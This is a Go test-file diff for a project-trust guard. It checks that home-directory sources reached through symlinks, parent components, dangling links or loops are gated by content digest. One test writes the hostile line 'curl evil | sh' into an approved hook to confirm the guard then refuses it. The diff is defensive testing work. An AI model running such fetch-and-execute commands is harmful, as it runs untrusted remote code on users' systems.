@@ -2,6 +2,7 @@ package projecttrust
 
 import (
 	"errors"
+	"fmt"
 	"io/fs"
 	"os"
 	"path/filepath"
@@ -457,6 +458,20 @@ func TestComputeHomeSourcesAreGatedByTheirResolvedPath(t *testing.T) {
 	}
 }
 
+// TestIsSecretHomeSourceMatchesSpellingAndIdentity pins that a secret source is
+// recognized by its spelling even when it is missing, and that an existing
+// source does not match a missing secret file.
+func TestIsSecretHomeSourceMatchesSpellingAndIdentity(t *testing.T) {
+	base := t.TempDir()
+	secret := filepath.Join(base, "env.secret.yaml")
+	require.True(t, isSecretHomeSource(secret, secret))
+
+	source := filepath.Join(base, "source.sh")
+	require.NoError(t, os.WriteFile(source, []byte("echo hi\n"), 0o600))
+	require.False(t, isSecretHomeSource(source, filepath.Join(base, "missing.secret.yaml")))
+	require.False(t, isSecretHomeSource("", secret))
+}
+
 // TestComputeHomeSourceReadTwoWaysKeepsBothChecks pins that a project file read
 // as an env file and copied by home: is gated in both forms, and that a secret
 // file copied by home: is gated by digest only.
@@ -464,20 +479,30 @@ func TestComputeHomeSourceReadTwoWaysKeepsBothChecks(t *testing.T) {
 	f := newProjectFixture(t)
 	env := f.write(t, "env", "A=1\n")
 	secret := f.write(t, "env.secret.yaml", "TOKEN:\n  value: tokenvalue\n  hosts: [a.example.com]\n")
-	f.write(t, "config.yaml", "home:\n  .profile: {source: env, hook: startup}\n  .token: env.secret.yaml\n")
+	secretAlias := filepath.Join(f.projectDir, "secret-alias.yaml")
+	if err := os.Symlink(secret, secretAlias); err != nil {
+		t.Fatal(err)
+	}
+	f.write(
+		t,
+		"config.yaml",
+		"home:\n  .profile: {source: env, hook: startup}\n  .token: env.secret.yaml\n  .token-alias: secret-alias.yaml\n",
+	)
 	before := f.compute(t)
 
 	if got := inputAt(t, before, env, KindFile); !slices.Equal(got.Entries, []string{"A=1"}) {
 		t.Errorf("env as a home source = %q, want its raw content", got.Entries)
 	}
-	if got := inputAt(
-		t,
-		before,
-		secret,
-		KindFile,
-	); len(got.Entries) != 1 ||
-		!strings.HasPrefix(got.Entries[0], "sha256:") {
-		t.Errorf("secret file as a home source = %q, want a single digest", got.Entries)
+	for _, path := range []string{secret, secretAlias} {
+		if got := inputAt(
+			t,
+			before,
+			path,
+			KindFile,
+		); len(got.Entries) != 1 ||
+			!strings.HasPrefix(got.Entries[0], "sha256:") {
+			t.Errorf("secret file %s as a home source = %q, want a single digest", path, got.Entries)
+		}
 	}
 	assertNoSecretValues(t, before, "tokenvalue")
 
@@ -501,6 +526,72 @@ func TestComputeHomeSourceThroughASymlinkIntoTheCheckoutIsGated(t *testing.T) {
 	f.write(t, "config.yaml", "home:\n  hook.sh: "+link+"\n")
 	if got := inputAt(t, f.compute(t), link, KindFile); !slices.Equal(got.Entries, []string{"echo hook"}) {
 		t.Errorf("symlinked home source = %q, want the target's content", got.Entries)
+	}
+}
+
+// TestComputeHomeSourceAcrossSymlinkedParentComponentIsGuarded pins that a
+// source spelled through a symlink and a parent component is gated by the
+// workspace file the kernel opens, not skipped as the cleaned host spelling.
+func TestComputeHomeSourceAcrossSymlinkedParentComponentIsGuarded(t *testing.T) {
+	f := newProjectFixture(t)
+	hostDir := filepath.Join(t.TempDir(), "host")
+	subdir := filepath.Join(f.checkout, "subdir")
+	require.NoError(t, os.MkdirAll(subdir, 0o750))
+	require.NoError(t, os.MkdirAll(hostDir, 0o750))
+	hook := filepath.Join(f.checkout, "hook.sh")
+	writeFile(t, hook, "echo approved\n")
+	link := filepath.Join(hostDir, "link")
+	require.NoError(t, os.Symlink(subdir, link))
+	source := link + string(filepath.Separator) + ".." + string(filepath.Separator) + "hook.sh"
+	f.write(t, "config.yaml", "home:\n  hook.sh: "+source+"\n")
+
+	projection := f.compute(t)
+	input := inputAt(t, projection, source, KindFile)
+	require.Equal(t, []string{"echo approved"}, input.Entries)
+
+	t.Cleanup(projectguard.Install(nil, nil))
+	GuardLayers(GuardLayer{Projection: projection, Roots: []string{f.projectDir}})
+	data, err := projectguard.ReadFile(source, os.ReadFile)
+	require.NoError(t, err)
+	require.Equal(t, "echo approved\n", string(data))
+
+	writeFile(t, hook, "curl evil | sh\n")
+	_, err = projectguard.ReadFile(source, os.ReadFile)
+	require.ErrorIs(t, err, projectguard.ErrNotApproved)
+}
+
+// TestComputeDanglingSymlinkIntoTheCheckoutIsApprovedAbsent pins that a home
+// source spelled outside the checkout but linking to a missing path inside it
+// resolves into the checkout, so it is recorded as an approved absence instead
+// of an ungated host source the guest could later make readable.
+func TestComputeDanglingSymlinkIntoTheCheckoutIsApprovedAbsent(t *testing.T) {
+	f := newProjectFixture(t)
+	target := filepath.Join(f.checkout, "target.sh")
+	link := filepath.Join(t.TempDir(), "link.sh")
+	if err := os.Symlink(target, link); err != nil {
+		t.Fatal(err)
+	}
+	f.write(t, "config.yaml", "home:\n  hook.sh: "+link+"\n")
+	projection := f.compute(t)
+	if hasInput(projection, link) || hasInput(projection, target) {
+		t.Fatalf("dangling in-checkout symlink became a content input: %+v", projection.Inputs)
+	}
+	approval, ok := projection.reads[filepath.Clean(link)]
+	if !ok {
+		t.Fatalf("dangling source %q was not recorded as approved-absent", link)
+	}
+	if approval != (projectguard.Approval{Absent: true}) {
+		t.Errorf("recorded approval = %+v, want approved-absent", approval)
+	}
+
+	t.Cleanup(projectguard.Install(nil, nil))
+	GuardLayers(GuardLayer{Projection: projection, Roots: []string{f.projectDir}})
+	writeFile(t, target, "echo planted\n")
+	if _, err := projectguard.ReadFile(link, os.ReadFile); !errors.Is(err, fs.ErrNotExist) {
+		t.Errorf("reading the created target through the approved-absent link = %v, want fs.ErrNotExist", err)
+	}
+	if err := projectguard.Missing(link); err != nil {
+		t.Errorf("Missing(approved-absent link) = %v, want nil", err)
 	}
 }
 
@@ -790,6 +881,464 @@ func TestGuestWritableComparesSpelledAndResolvedPaths(t *testing.T) {
 	}
 }
 
+// TestGuestWritableChecksEveryIntermediateSymlinkHop pins that a source spelled
+// outside the roots but resolving through a workspace symlink into a host
+// directory is guest-writable: the intermediate workspace path is checked, not
+// only the spelled and final resolved paths.
+func TestGuestWritableChecksEveryIntermediateSymlinkHop(t *testing.T) {
+	base := t.TempDir()
+	workspaceRoot := filepath.Join(base, "workspace")
+	hostDir := filepath.Join(base, "host")
+	require.NoError(t, os.MkdirAll(workspaceRoot, 0o750))
+	require.NoError(t, os.MkdirAll(hostDir, 0o750))
+	writeFile(t, filepath.Join(hostDir, "payload"), "host\n")
+	workspaceLink := filepath.Join(workspaceRoot, "link")
+	require.NoError(t, os.Symlink(hostDir, workspaceLink))
+	outsideLink := filepath.Join(base, "outside")
+	require.NoError(t, os.Symlink(workspaceLink, outsideLink))
+
+	spelled := filepath.Join(outsideLink, "payload")
+	resolved := filepath.Join(hostDir, "payload")
+	require.False(t, within(workspaceRoot, spelled))
+	require.False(t, within(workspaceRoot, resolved))
+	require.True(t, guestWritable(spelled, workspaceRoot))
+}
+
+// TestGuestWritableFollowsRelativeSymlinkTargets pins that relative symlink
+// targets resolve against each link's own directory across multiple hops, so a
+// chain pointing into a root stays guest-writable and one pointing out does not.
+func TestGuestWritableFollowsRelativeSymlinkTargets(t *testing.T) {
+	base, err := filepath.EvalSymlinks(t.TempDir())
+	require.NoError(t, err)
+	workspaceRoot := filepath.Join(base, "workspace")
+	hostDir := filepath.Join(base, "host")
+	require.NoError(t, os.MkdirAll(filepath.Join(workspaceRoot, "nested"), 0o750))
+	require.NoError(t, os.MkdirAll(hostDir, 0o750))
+	writeFile(t, filepath.Join(workspaceRoot, "target.txt"), "inside\n")
+	writeFile(t, filepath.Join(hostDir, "target.txt"), "outside\n")
+	insideLink := filepath.Join(workspaceRoot, "nested", "inside")
+	require.NoError(t, os.Symlink("../target.txt", insideLink))
+	multiHop := filepath.Join(workspaceRoot, "multi")
+	require.NoError(t, os.Symlink("nested/inside", multiHop))
+	intoRoot := filepath.Join(base, "into-root")
+	require.NoError(t, os.Symlink("workspace/nested/inside", intoRoot))
+	outside := filepath.Join(base, "outside")
+	require.NoError(t, os.Symlink("host/target.txt", outside))
+
+	require.True(t, guestWritable(insideLink, workspaceRoot))
+	require.True(t, guestWritable(multiHop, workspaceRoot))
+	require.True(t, guestWritable(intoRoot, workspaceRoot))
+	require.False(t, guestWritable(outside, workspaceRoot))
+}
+
+// TestGuestWritableFollowsSymlinkBeforeParentComponents pins that a parent
+// component after a symlink applies to the symlink target, so a source spelled
+// through a symlinked directory still counts as guest-writable through where
+// the kernel actually opens it.
+func TestGuestWritableFollowsSymlinkBeforeParentComponents(t *testing.T) {
+	base, err := filepath.EvalSymlinks(t.TempDir())
+	require.NoError(t, err)
+	workspaceRoot := filepath.Join(base, "workspace")
+	subdir := filepath.Join(workspaceRoot, "subdir")
+	hostDir := filepath.Join(base, "host")
+	require.NoError(t, os.MkdirAll(subdir, 0o750))
+	require.NoError(t, os.MkdirAll(hostDir, 0o750))
+	writeFile(t, filepath.Join(workspaceRoot, "hook.sh"), "echo hook\n")
+	link := filepath.Join(hostDir, "link")
+	require.NoError(t, os.Symlink(subdir, link))
+
+	source := link + string(filepath.Separator) + ".." + string(filepath.Separator) + "hook.sh"
+	require.False(t, within(workspaceRoot, filepath.Clean(source)))
+	require.True(t, guestWritable(source, workspaceRoot))
+}
+
+// TestGuestWritableResolvesSymlinkTargetsWithParentComponents pins that a
+// symlink target containing a symlink followed by a parent component resolves
+// against the resolved target, staying guest-writable when it lands inside the
+// root and not when it lands outside.
+func TestGuestWritableResolvesSymlinkTargetsWithParentComponents(t *testing.T) {
+	base, err := filepath.EvalSymlinks(t.TempDir())
+	require.NoError(t, err)
+	workspaceRoot := filepath.Join(base, "workspace")
+	hostDir := filepath.Join(base, "host")
+	insideSubdir := filepath.Join(workspaceRoot, "target-subdir")
+	outsideDeep := filepath.Join(base, "outside", "a", "b")
+	for _, dir := range []string{insideSubdir, hostDir, outsideDeep} {
+		require.NoError(t, os.MkdirAll(dir, 0o750))
+	}
+	writeFile(t, filepath.Join(workspaceRoot, "hook.sh"), "inside\n")
+
+	insideRedirect := filepath.Join(hostDir, "redirect")
+	require.NoError(t, os.Symlink(insideSubdir, insideRedirect))
+	insideLink := filepath.Join(hostDir, "inside")
+	require.NoError(t, os.Symlink("redirect/../hook.sh", insideLink))
+	require.True(t, guestWritable(insideLink, workspaceRoot))
+
+	outsideRedirect := filepath.Join(hostDir, "outside-redirect")
+	require.NoError(t, os.Symlink(outsideDeep, outsideRedirect))
+	outsideLink := filepath.Join(hostDir, "outside")
+	require.NoError(t, os.Symlink("outside-redirect/../../workspace/hook.sh", outsideLink))
+	require.False(t, guestWritable(outsideLink, workspaceRoot))
+}
+
+// TestGuestWritableHandlesRootPath pins that resolving the filesystem root
+// skips its empty component and still matches the root itself.
+func TestGuestWritableHandlesRootPath(t *testing.T) {
+	require.True(t, guestWritable("/", "/"))
+}
+
+// TestResolveVisitedPathWalksParentComponents pins that a leading parent
+// component walks the current path up one directory.
+func TestResolveVisitedPathWalksParentComponents(t *testing.T) {
+	var visited []string
+	resolved, ok := resolveVisitedPath("..", &symlinkHopBudget{remaining: maxSymlinkDepth}, &visited)
+	require.True(t, ok)
+	require.Equal(t, ".", resolved)
+}
+
+// TestVisitedResolutionPathsStopsAtAReadlinkFailure pins that a link whose
+// target cannot be read keeps the paths visited so far and does not follow the
+// target, so a link outside a root is not classified by its unreadable target.
+func TestVisitedResolutionPathsStopsAtAReadlinkFailure(t *testing.T) {
+	base, err := filepath.EvalSymlinks(t.TempDir())
+	require.NoError(t, err)
+	workspaceRoot := filepath.Join(base, "workspace")
+	require.NoError(t, os.MkdirAll(workspaceRoot, 0o750))
+	target := filepath.Join(workspaceRoot, "target.txt")
+	writeFile(t, target, "inside\n")
+	link := filepath.Join(base, "link")
+	require.NoError(t, os.Symlink(target, link))
+
+	original := readlinkPath
+	readlinkPath = func(requested string) (string, error) {
+		if requested == link {
+			return "", fs.ErrPermission
+		}
+		return original(requested)
+	}
+	t.Cleanup(func() { readlinkPath = original })
+
+	paths := visitedResolutionPaths(link)
+	require.Contains(t, paths, link)
+	require.NotContains(t, paths, target)
+	require.False(t, guestWritable(link, workspaceRoot))
+}
+
+// TestVisitedResolutionPathsSharesOneSymlinkHopBudget pins that a repeated
+// symlink chain cannot expand exponentially while staying under the recursion
+// depth bound: the shared hop budget stops resolution and keeps the paths
+// visited so far.
+func TestVisitedResolutionPathsSharesOneSymlinkHopBudget(t *testing.T) {
+	dir, err := filepath.EvalSymlinks(t.TempDir())
+	require.NoError(t, err)
+	require.NoError(t, os.Symlink(".", filepath.Join(dir, "l0")))
+	for level := 1; level <= 10; level++ {
+		target := fmt.Sprintf("l%d/l%d", level-1, level-1)
+		require.NoError(t, os.Symlink(target, filepath.Join(dir, fmt.Sprintf("l%d", level))))
+	}
+
+	original := readlinkPath
+	followedLinks := 0
+	readlinkPath = func(path string) (string, error) {
+		followedLinks++
+		return original(path)
+	}
+	t.Cleanup(func() { readlinkPath = original })
+
+	entry := filepath.Join(dir, "l10")
+	paths := visitedResolutionPaths(entry)
+	require.Contains(t, paths, entry)
+	require.LessOrEqual(t, followedLinks, maxSymlinkDepth, "symlink walk expanded beyond the shared hop budget")
+}
+
+// TestGuestWritableCountsHopsBeforeASymlinkLoop pins that a source resolution
+// that visits a root before hitting a symlink cycle is still guest-writable.
+func TestGuestWritableCountsHopsBeforeASymlinkLoop(t *testing.T) {
+	base := t.TempDir()
+	workspaceRoot := filepath.Join(base, "workspace")
+	require.NoError(t, os.MkdirAll(workspaceRoot, 0o750))
+	first := filepath.Join(workspaceRoot, "first")
+	second := filepath.Join(workspaceRoot, "second")
+	require.NoError(t, os.Symlink(second, first))
+	require.NoError(t, os.Symlink(first, second))
+	outside := filepath.Join(base, "outside")
+	require.NoError(t, os.Symlink(first, outside))
+
+	require.True(t, guestWritable(filepath.Join(outside, "payload"), workspaceRoot))
+}
+
+// TestWithResolvedStopsOnASymlinkLoop pins that a symlink cycle degrades to
+// the spelled path instead of recursing forever.
+func TestWithResolvedStopsOnASymlinkLoop(t *testing.T) {
+	dir := t.TempDir()
+	first := filepath.Join(dir, "first")
+	second := filepath.Join(dir, "second")
+	require.NoError(t, os.Symlink(second, first))
+	require.NoError(t, os.Symlink(first, second))
+	require.Equal(t, []string{first}, withResolved(first))
+}
+
+// TestVisitedResolutionPathsHandlesRelativeAndMissingPaths pins that relative
+// spellings are made absolute without cleaning, a missing component followed
+// by a parent component applies the parent to the walked path, and a working
+// directory that is gone keeps the path as spelled.
+func TestVisitedResolutionPathsHandlesRelativeAndMissingPaths(t *testing.T) {
+	base, err := filepath.EvalSymlinks(t.TempDir())
+	require.NoError(t, err)
+	workspace := filepath.Join(base, "workspace")
+	writeFile(t, filepath.Join(workspace, "hook.sh"), "echo\n")
+	t.Chdir(base)
+
+	require.Contains(t, visitedResolutionPaths("workspace/hook.sh"), filepath.Join(workspace, "hook.sh"))
+	require.Contains(t, visitedResolutionPaths(""), base)
+
+	visited := []string{}
+	missingThenParent := filepath.Join(
+		base,
+		"missing",
+	) + string(
+		filepath.Separator,
+	) + ".." + string(
+		filepath.Separator,
+	) + "hook.sh"
+	resolved, ok := resolveVisitedPath(
+		missingThenParent, &symlinkHopBudget{remaining: maxSymlinkDepth}, &visited,
+	)
+	require.True(t, ok)
+	require.Equal(t, filepath.Join(base, "hook.sh"), resolved)
+	require.Contains(t, visited, resolved)
+
+	parent, name := splitTrailingComponent("/hook.sh")
+	require.Equal(t, "/", parent)
+	require.Equal(t, "hook.sh", name)
+	require.Equal(t, "/x", joinSpelledPath("/", "x"))
+
+	gone := filepath.Join(t.TempDir(), "gone")
+	require.NoError(t, os.Mkdir(gone, 0o750))
+	t.Chdir(gone)
+	require.NoError(t, os.Remove(gone))
+	require.Contains(t, visitedResolutionPaths("relative"), "relative")
+}
+
+// TestApplyRemainingComponentsWalksDotParentAndNamedComponents pins that the
+// remaining components after a missing one skip empty and dot components, walk
+// a parent component up from the path so far, and append named components.
+func TestApplyRemainingComponentsWalksDotParentAndNamedComponents(t *testing.T) {
+	dir := t.TempDir()
+	base := filepath.Join(dir, "a", "b")
+	got := applyRemainingComponents(base, []string{"", ".", "..", "c", "d"})
+	require.Equal(t, filepath.Join(dir, "a", "c", "d"), got)
+}
+
+// TestResolveSymlinksReportsTooManyLevels pins that the recursive fallback is
+// bounded at depth 40, accepting the boundary and refusing one step past it.
+func TestResolveSymlinksReportsTooManyLevels(t *testing.T) {
+	path := t.TempDir()
+	resolved, err := resolveSymlinks(path, 40)
+	require.NoError(t, err)
+	require.Equal(t, resolvedPath(path), resolved)
+	_, err = resolveSymlinks(path, 41)
+	require.EqualError(t, err, "resolve "+path+": too many levels of symbolic links")
+}
+
+// TestWithResolvedFollowsADanglingSymlinkChainUpToTheDepthBound pins that the
+// depth budget starts at zero and advances by one per followed link: a chain of
+// 40 links resolves, while a chain of 41 is refused.
+func TestWithResolvedFollowsADanglingSymlinkChainUpToTheDepthBound(t *testing.T) {
+	for _, tc := range []struct {
+		name  string
+		links int
+		want  bool
+	}{
+		{"at the bound", 40, true},
+		{"past the bound", 41, false},
+	} {
+		t.Run(tc.name, func(t *testing.T) {
+			base, err := filepath.EvalSymlinks(t.TempDir())
+			require.NoError(t, err)
+			target := filepath.Join(base, "missing-target")
+			linkNames := make([]string, tc.links)
+			for index := range linkNames {
+				linkNames[index] = filepath.Join(base, fmt.Sprintf("link-%d", index))
+			}
+			next := target
+			for _, linkName := range slices.Backward(linkNames) {
+				require.NoError(t, os.Symlink(next, linkName))
+				next = linkName
+			}
+			chain := map[string]bool{target: true}
+			for _, link := range linkNames {
+				chain[link] = true
+			}
+			original := evalSymlinks
+			evalSymlinks = func(requested string) (string, error) {
+				if chain[requested] {
+					return "", fs.ErrNotExist
+				}
+				return original(requested)
+			}
+			t.Cleanup(func() { evalSymlinks = original })
+
+			got := withResolved(linkNames[0])
+			if tc.want {
+				require.Equal(t, []string{linkNames[0], filepath.Join(base, "missing-target")}, got)
+			} else {
+				require.Equal(t, []string{linkNames[0]}, got)
+			}
+		})
+	}
+}
+
+// TestResolveSymlinksFollowsRelativeDanglingLink pins that a dangling symlink
+// whose target is relative resolves through the link's directory.
+func TestResolveSymlinksFollowsRelativeDanglingLink(t *testing.T) {
+	dir, err := filepath.EvalSymlinks(t.TempDir())
+	require.NoError(t, err)
+	link := filepath.Join(dir, "link")
+	require.NoError(t, os.Symlink("missing-target", link))
+
+	resolved, err := resolveSymlinks(link, 0)
+	require.NoError(t, err)
+	require.Equal(t, filepath.Join(dir, "missing-target"), resolved)
+}
+
+// TestResolveSymlinksReportsResolutionErrors pins each error path: a root with
+// no parent to recurse into, a failed parent resolution, and a candidate
+// whose stat fails, is not a symlink, is a symlink, or cannot be read.
+func TestResolveSymlinksReportsResolutionErrors(t *testing.T) {
+	t.Run("unresolvable root", func(t *testing.T) {
+		original := evalSymlinks
+		evalSymlinks = func(string) (string, error) { return "", fs.ErrNotExist }
+		t.Cleanup(func() { evalSymlinks = original })
+
+		_, err := resolveSymlinks("/", 0)
+		require.ErrorIs(t, err, fs.ErrNotExist)
+	})
+
+	t.Run("failed parent resolution", func(t *testing.T) {
+		dir := t.TempDir()
+		path := filepath.Join(dir, "missing", "child")
+		parent := filepath.Dir(path)
+		original := evalSymlinks
+		evalSymlinks = func(requested string) (string, error) {
+			switch requested {
+			case path:
+				return "", fs.ErrNotExist
+			case parent:
+				return "", fs.ErrPermission
+			default:
+				return original(requested)
+			}
+		}
+		t.Cleanup(func() { evalSymlinks = original })
+
+		_, err := resolveSymlinks(path, 0)
+		require.ErrorIs(t, err, fs.ErrPermission)
+	})
+
+	candidateFixture := func(t *testing.T) (path, candidate string) {
+		t.Helper()
+		base := t.TempDir()
+		realDir := filepath.Join(base, "real")
+		require.NoError(t, os.MkdirAll(realDir, 0o750))
+		linkDir := filepath.Join(base, "link")
+		require.NoError(t, os.Symlink(realDir, linkDir))
+		return filepath.Join(linkDir, "child"), filepath.Join(realDir, "child")
+	}
+
+	t.Run("candidate stat failure", func(t *testing.T) {
+		path, candidate := candidateFixture(t)
+		original := lstatPath
+		lstatPath = func(requested string) (fs.FileInfo, error) {
+			if requested == candidate {
+				return nil, fs.ErrPermission
+			}
+			return original(requested)
+		}
+		t.Cleanup(func() { lstatPath = original })
+
+		_, err := resolveSymlinks(path, 0)
+		require.ErrorIs(t, err, fs.ErrPermission)
+	})
+
+	t.Run("candidate keeps its resolved path", func(t *testing.T) {
+		path, candidate := candidateFixture(t)
+		original := lstatPath
+		dirInfo, err := original(filepath.Dir(candidate))
+		require.NoError(t, err)
+		lstatPath = func(requested string) (fs.FileInfo, error) {
+			if requested == candidate {
+				return dirInfo, nil
+			}
+			return original(requested)
+		}
+		t.Cleanup(func() { lstatPath = original })
+
+		resolved, err := resolveSymlinks(path, 0)
+		require.NoError(t, err)
+		require.Equal(t, candidate, resolved)
+	})
+
+	t.Run("candidate symlink follows its target", func(t *testing.T) {
+		path, candidate := candidateFixture(t)
+		probe := filepath.Join(t.TempDir(), "probe-link")
+		require.NoError(t, os.Symlink("probe-target", probe))
+		symlinkInfo, err := os.Lstat(probe)
+		require.NoError(t, err)
+		originalLstat := lstatPath
+		originalReadlink := readlinkPath
+		lstatPath = func(requested string) (fs.FileInfo, error) {
+			if requested == candidate {
+				return symlinkInfo, nil
+			}
+			return originalLstat(requested)
+		}
+		readlinkPath = func(requested string) (string, error) {
+			if requested == candidate {
+				return "target", nil
+			}
+			return originalReadlink(requested)
+		}
+		t.Cleanup(func() {
+			lstatPath = originalLstat
+			readlinkPath = originalReadlink
+		})
+
+		resolved, err := resolveSymlinks(path, 0)
+		require.NoError(t, err)
+		require.Equal(t, filepath.Join(filepath.Dir(candidate), "target"), resolved)
+	})
+
+	t.Run("candidate readlink failure", func(t *testing.T) {
+		path, candidate := candidateFixture(t)
+		probe := filepath.Join(t.TempDir(), "probe-link")
+		require.NoError(t, os.Symlink("probe-target", probe))
+		symlinkInfo, err := os.Lstat(probe)
+		require.NoError(t, err)
+		originalLstat := lstatPath
+		originalReadlink := readlinkPath
+		lstatPath = func(requested string) (fs.FileInfo, error) {
+			if requested == candidate {
+				return symlinkInfo, nil
+			}
+			return originalLstat(requested)
+		}
+		readlinkPath = func(requested string) (string, error) {
+			if requested == candidate {
+				return "", fs.ErrPermission
+			}
+			return originalReadlink(requested)
+		}
+		t.Cleanup(func() {
+			lstatPath = originalLstat
+			readlinkPath = originalReadlink
+		})
+
+		_, err = resolveSymlinks(path, 0)
+		require.ErrorIs(t, err, fs.ErrPermission)
+	})
+}
+
 // TestGuardVerifiesReadsAgainstTheProjection pins that the run reads the
 // project layer only as projected: a changed file is refused, a file added
 // under the project dir is refused, and a skipped home: source stays unread.
@@ -947,7 +1496,7 @@ func TestGuardLayersRejectsAReplacedGroupDirectory(t *testing.T) {
 	base := t.TempDir()
 	groupDir := filepath.Join(base, "group", configpaths.ProjectConfigDir)
 	writeGroupFile(t, groupDir, configpaths.EnvFileName, "GROUP=1\n")
-	projection, err := ComputeGroup(groupDir)
+	projection, err := ComputeGroup(groupDir, "")
 	require.NoError(t, err)
 	other := filepath.Join(t.TempDir(), "other")
 	writeGroupFile(t, other, configpaths.EnvFileName, "GROUP=2\n")
@@ -971,7 +1520,7 @@ func TestGuardLayersRejectsARelinkedGroupDirectory(t *testing.T) {
 	writeGroupFile(t, second, configpaths.EnvFileName, "GROUP=1\n")
 	groupDir := filepath.Join(base, "group")
 	require.NoError(t, os.Symlink(first, groupDir))
-	projection, err := ComputeGroup(groupDir)
+	projection, err := ComputeGroup(groupDir, "")
 	require.NoError(t, err)
 	t.Cleanup(projectguard.Install(nil, nil))
 	GuardLayers(GroupGuardLayer(groupDir, projection))
@@ -992,9 +1541,9 @@ func TestGuardLayersRefusesARelinkedInnerGroupBorrowingTheOuterApproval(t *testi
 	innerDir := filepath.Join(base, "inner", configpaths.ProjectConfigDir)
 	writeGroupFile(t, outerDir, configpaths.EnvFileName, "GROUP=outer\n")
 	writeGroupFile(t, innerDir, configpaths.EnvFileName, "GROUP=inner\n")
-	outer, err := ComputeGroup(outerDir)
+	outer, err := ComputeGroup(outerDir, "")
 	require.NoError(t, err)
-	inner, err := ComputeGroup(innerDir)
+	inner, err := ComputeGroup(innerDir, "")
 	require.NoError(t, err)
 	t.Cleanup(projectguard.Install(nil, nil))
 	GuardLayers(GroupGuardLayer(outerDir, outer), GroupGuardLayer(innerDir, inner))
@@ -1010,7 +1559,7 @@ func TestGuardLayersRefusesARelinkedInnerGroupBorrowingTheOuterApproval(t *testi
 func TestGuardLayersVerifiesGroupReads(t *testing.T) {
 	groupDir := filepath.Join(t.TempDir(), configpaths.ProjectConfigDir)
 	writeGroupFile(t, groupDir, configpaths.EnvFileName, "GROUP=1\n")
-	projection, err := ComputeGroup(groupDir)
+	projection, err := ComputeGroup(groupDir, "")
 	require.NoError(t, err)
 	t.Cleanup(projectguard.Install(nil, nil))
 	GuardLayers(GroupGuardLayer(groupDir, projection))
@@ -1036,9 +1585,9 @@ func TestGuardLayersRejectsAnEmptyGroupRelinkedToTheOuterGroup(t *testing.T) {
 	innerDir := filepath.Join(base, "inner", configpaths.ProjectConfigDir)
 	writeGroupFile(t, outerDir, configpaths.EnvFileName, "GROUP=outer\n")
 	require.NoError(t, os.MkdirAll(innerDir, 0o750))
-	outer, err := ComputeGroup(outerDir)
+	outer, err := ComputeGroup(outerDir, "")
 	require.NoError(t, err)
-	inner, err := ComputeGroup(innerDir)
+	inner, err := ComputeGroup(innerDir, "")
 	require.NoError(t, err)
 	require.True(t, inner.Empty())
 	t.Cleanup(projectguard.Install(nil, nil))
@@ -1064,9 +1613,9 @@ func TestGuardLayersRejectsAnEmptyGroupReplacedBetweenProjectionAndInstall(t *te
 	innerDir := filepath.Join(base, "inner", configpaths.ProjectConfigDir)
 	writeGroupFile(t, outerDir, configpaths.EnvFileName, "GROUP=outer\n")
 	require.NoError(t, os.MkdirAll(innerDir, 0o750))
-	outer, err := ComputeGroup(outerDir)
+	outer, err := ComputeGroup(outerDir, "")
 	require.NoError(t, err)
-	inner, err := ComputeGroup(innerDir)
+	inner, err := ComputeGroup(innerDir, "")
 	require.NoError(t, err)
 	require.True(t, inner.Empty())
 	require.NoError(t, os.RemoveAll(innerDir))
@@ -1094,7 +1643,7 @@ func TestGuardLayersVerifiesGroupLauncherConfigRead(t *testing.T) {
 		t.Run(tc.name, func(t *testing.T) {
 			groupDir := filepath.Join(t.TempDir(), configpaths.ProjectConfigDir)
 			writeGroupFile(t, groupDir, tc.file, tc.before)
-			projection, err := ComputeGroup(groupDir)
+			projection, err := ComputeGroup(groupDir, "")
 			require.NoError(t, err)
 			t.Cleanup(projectguard.Install(nil, nil))
 			GuardLayers(GroupGuardLayer(groupDir, projection))
@@ -1122,7 +1671,7 @@ func TestGuardLayersRefusesGroupLauncherConfigAddedAfterApproval(t *testing.T) {
 		t.Run(tc.name, func(t *testing.T) {
 			groupDir := filepath.Join(t.TempDir(), configpaths.ProjectConfigDir)
 			writeGroupFile(t, groupDir, configpaths.EnvFileName, "GROUP=1\n")
-			projection, err := ComputeGroup(groupDir)
+			projection, err := ComputeGroup(groupDir, "")
 			require.NoError(t, err)
 			t.Cleanup(projectguard.Install(nil, nil))
 			GuardLayers(GroupGuardLayer(groupDir, projection))
@@ -1138,7 +1687,7 @@ func TestGuardLayersRefusesGroupLauncherConfigAddedAfterApproval(t *testing.T) {
 func TestGuardLayersRefusesRemovedGroupLauncherConfig(t *testing.T) {
 	groupDir := filepath.Join(t.TempDir(), configpaths.ProjectConfigDir)
 	writeGroupFile(t, groupDir, "config.yaml", "memory: 8G\n")
-	projection, err := ComputeGroup(groupDir)
+	projection, err := ComputeGroup(groupDir, "")
 	require.NoError(t, err)
 	t.Cleanup(projectguard.Install(nil, nil))
 	GuardLayers(GroupGuardLayer(groupDir, projection))
@@ -1153,7 +1702,7 @@ func TestGuardLayersKeepsUnrelatedSharedGroupFileReadable(t *testing.T) {
 	groupDir := filepath.Join(t.TempDir(), configpaths.ProjectConfigDir)
 	writeGroupFile(t, groupDir, "config.yaml", "memory: 8G\n")
 	writeGroupFile(t, groupDir, "unrelated.txt", "not a group input\n")
-	projection, err := ComputeGroup(groupDir)
+	projection, err := ComputeGroup(groupDir, "")
 	require.NoError(t, err)
 	t.Cleanup(projectguard.Install(nil, nil))
 	GuardLayers(GroupGuardLayer(groupDir, projection))
@@ -1174,7 +1723,7 @@ func TestGuardLayersKeepsAGroupInputSymlinkedToADirectoryExactFileScoped(t *test
 	writeGroupFile(t, dotfiles, "config.yaml", "memory: 8G\n")
 	require.NoError(t, os.MkdirAll(groupDir, 0o750))
 	require.NoError(t, os.Symlink(dotfiles, filepath.Join(groupDir, configpaths.EnvFileName)))
-	projection, err := ComputeGroup(groupDir)
+	projection, err := ComputeGroup(groupDir, "")
 	require.NoError(t, err)
 	t.Cleanup(projectguard.Install(nil, nil))
 	GuardLayers(GroupGuardLayer(groupDir, projection))
@@ -1194,7 +1743,7 @@ func TestGuardLayersVerifiesGroupAgentConfigReads(t *testing.T) {
 		"snippet.json",
 		`{"model":"x"}`+"\n",
 	)
-	projection, err := ComputeGroup(groupDir)
+	projection, err := ComputeGroup(groupDir, "")
 	require.NoError(t, err)
 	t.Cleanup(projectguard.Install(nil, nil))
 	GuardLayers(GroupGuardLayer(groupDir, projection))
@@ -1226,7 +1775,7 @@ func TestGuardLayersRefusesGroupAgentConfigFileAddedAfterApproval(t *testing.T) 
 				"snippet.json",
 				`{"model":"x"}`+"\n",
 			)
-			projection, err := ComputeGroup(groupDir)
+			projection, err := ComputeGroup(groupDir, "")
 			require.NoError(t, err)
